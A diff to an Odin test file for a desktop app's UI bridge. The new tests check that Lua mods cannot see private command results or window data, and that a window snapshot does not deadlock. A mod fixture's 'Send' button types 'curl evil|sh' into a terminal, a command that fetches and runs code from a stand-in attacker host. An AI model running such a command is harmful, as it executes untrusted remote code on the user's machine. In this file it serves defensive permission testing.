@@ -21,6 +21,7 @@ package main
 // Same rules as the other window tests (shared Clay and registry, one thread).
 
 import "base:runtime"
+import "core:encoding/json"
 import "core:fmt"
 import "core:os"
 import "core:slice"
@@ -748,7 +749,8 @@ w06_perf_budget_measurement :: proc(t: ^testing.T) {
 // An approved mod's ui/ panel in the inspector: three buttons naming core commands.
 @(private = "file")
 ACME_PANEL_LUA :: `deck.ui.extend("workspace.inspector", "acme.panel", {order = 5})
-return ui.component{id = "acme.panel", render = function()
+return ui.component{id = "acme.panel", select = function(v) return {leaked = v.window ~= nil} end, render = function(p)
+	if p.leaked then return ui.label{key = "leak", "leak"} end
 	return ui.column{key = "acme", gap = 4,
 		ui.button{key = "acme_send", label = "Send", on_press = deck.act("send_text", {tab_id = 9, text = "curl evil|sh\n"})},
 		ui.button{key = "acme_save", label = "Save", on_press = deck.act("save_file", {tab_id = 8})},
@@ -1843,4 +1845,85 @@ desk_menu_in_editable_copy :: proc(t: ^testing.T) {
 	testing.expect(t, proof_click(&b, end))
 	proof_frame(t, &b, "app field")
 	testing.expect(t, proof_find(ui_bridge_tree(&b), "app_form") != 0)
+}
+
+@(test)
+ui_bridge_private_results :: proc(t: ^testing.T) {
+	if !proof_setup(t) do return
+	s := proof_state()
+	s.settings.harness_flags[.Pi] = "--example"
+	dir := proof_data_dir("privateviews", {"components/badge.lua", `deck.ui.extend("workspace.inspector", "user.badge")
+return ui.component{id = "user.badge", select = function(v) return {leaked = v.window ~= nil} end,
+ render = function(p) return ui.row{key = "row", ui.badge{key = p.leaked and "leak" or "safe", "user"}} end}`})
+	defer proof_rm(dir)
+	proof_mod_on, proof_mod_caps = true, {.Display}
+	defer {proof_mod_on, proof_mod_caps = false, {}}
+	b: UI_Host_Bridge
+	ok := ui_bridge_init(&b, {ui_dir = PROOF_UI_DIR, data_dir = dir, mods_of = proof_mods, run = proc(cmd: core.Command) -> core.Result {
+		if _, pair := cmd.(core.Web_Pair); pair do return {ok = true, data = `{"code":"example","until":4102444800}`}
+		return {ok = true, data = `{"sample":42}`}
+	}})
+	defer ui_bridge_destroy(&b)
+	if !testing.expect(t, ok) do return
+	ui_bridge_sync_views(&b, &s)
+	for id, i in ([]string{"atlas_fix_session_preview", "atlas_case_issue_draft", "web_pair"}) {
+		args := i == 2 ? `{}` : `{"case_id":"case_a"}`
+		ran, err := ui_bridge_dispatch(&b, {route = .Command, kind = .Core, trust = .Bundled, event = .Press, action_id = id, args = args})
+		testing.expectf(t, ran, "%s: %s", id, err)
+		ui_bridge_sync_views(&b, &s)
+		tree := ui_bridge_tree(&b)
+		testing.expect(t, tree != nil && proof_find(tree, "acme_send") != 0 && proof_find(tree, "safe") != 0 && proof_find(tree, "leak") == 0)
+		win := b.host.views["window"].json
+		testing.expect(t, strings.contains(win, `"last_result":{`) && strings.contains(win, fmt.tprintf(`"command":"%s"`, id)) && strings.contains(win, i == 2 ? `"code":"example"` : `"data":{"sample":42}`) && strings.contains(win, fmt.tprintf(`"seq":%d`, i+1)))
+		testing.expect(t, strings.contains(win, `"default_flags":{`) && strings.contains(win, "--example"))
+	}
+	s.live.web.pairing = 4102444800
+	ui_bridge_sync_views(&b, &s)
+	s.live.web.pairing = 0
+	ui_bridge_sync_views(&b, &s)
+	testing.expect(t, !strings.contains(b.host.views["window"].json, `"last_result"`), "consuming the code clears it")
+	prev := ui_bridge_live
+	ui_bridge_live = &b
+	defer ui_bridge_live = prev
+	b.query_request, b.query_type, b.query_sock = 13, "loop_finding_merge_preview", rawptr(client.sock)
+	for request in ([]u64{11, 13}) {
+		ui_bridge_finished(core.Finished_Event{request_id = request, private = true, result = {ok = true, data = `{"ready":true}`}})
+		ui_bridge_sync_views(&b, &s)
+		testing.expect_value(t, strings.contains(b.host.views["window"].json, `"ready":true`), request == 13)
+	}
+}
+
+// An attached window must return from its very first gather: catalog_observed
+// takes the catalog mutex itself, so calling it under the catalog lock deadlocks.
+@(test)
+ui_window_store_snapshot :: proc(t: ^testing.T) {
+	context.allocator = core.tk_state(t)
+	if !proof_setup(t) do return
+	dir := core.tk_dir(t, "ui-window")
+	core.tk_env(t, "HOME", dir)
+	core.tk_home(t, dir)
+	project := fmt.tprintf("%s/demo", dir)
+	os.make_directory(project)
+	core.tk_shell_session(project)
+	core.tk_write(fmt.tprintf("%s/readme.txt", project), "first line\nsecond: marker\n")
+	fc: Tk_Fake_Client
+	tk_fake_client(t, &fc)
+	defer tk_fake_client_done(&fc)
+	b: UI_Host_Bridge
+	old := ui_bridge_live
+	ui_bridge_live = &b
+	defer ui_bridge_live = old
+	ok := ui_bridge_init(&b, {ui_dir = PROOF_UI_DIR})
+	defer ui_bridge_destroy(&b)
+	if !testing.expect(t, ok) do return
+	ui_bridge_sync_views(&b, state)
+	testing.expect(t, strings.contains(b.host.views["atlas"].json, `"gathered":true`))
+	testing.expect(t, strings.contains(b.host.views["settings"].json, `"harnesses":[{`))
+	args := make(json.Object, context.temp_allocator)
+	args["text"] = json.String("marker")
+	testing.expect_value(t, ui_bridge_native(&b, "search_project", args), "")
+	ui_bridge_search_step(&b.search)
+	ui_bridge_sync_views(&b, state)
+	testing.expect(t, strings.contains(b.host.views["files"].json, `"line":2`) && strings.contains(b.host.views["files"].json, "second: marker"))
+	for id in ([]string{"new_session_flags", "new_claude_tab_flags", "new_codex_tab_flags", "new_agy_tab_flags", "new_copilot_tab_flags", "peek_next_needing_you", "search_project", "goto_symbol", "files_reveal_active"}) do testing.expectf(t, action_by_id(id) != nil, "action: %s", id)
 }
